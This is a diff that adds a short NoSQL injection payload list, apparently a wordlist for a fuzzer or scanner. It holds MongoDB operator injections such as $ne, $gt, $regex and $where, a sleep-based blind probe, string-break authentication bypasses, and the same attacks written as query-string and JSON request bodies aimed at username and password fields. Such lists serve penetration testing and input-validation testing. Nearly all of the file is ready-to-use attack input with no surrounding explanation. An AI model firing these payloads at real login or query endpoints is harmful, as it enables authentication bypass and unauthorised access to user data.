@@ -1,0 +1,20 @@
+{"$ne": null}
+{"$gt": ""}
+{"$regex": ".*"}
+{"$where": "sleep(5000)"}
+{"$where": "this.password.length > 0"}
+' || '1'=='1
+'; return true; var x='
+' && this.password.match(/.*/)//
+true, $where: '1 == 1'
+{"$nin": ["a"]}
+{"$exists": true}
+RAWQ:username[$ne]=admin&password[$ne]=x
+RAWQ:user[$regex]=^adm&pass[$gt]=
+RAWQ:login[$gt]=&pwd[$gt]=
+RAWQ:filter[$where]=sleep(1000)
+JSON:{"username":"admin","password":{"$ne":null}}
+JSON:{"username":{"$regex":"^a"},"password":{"$gt":""}}
+JSON:{"$where":"function(){return true}"}
+JSON:{"user":{"$in":["admin","root"]},"pass":{"$exists":true}}
+db.users.find({})
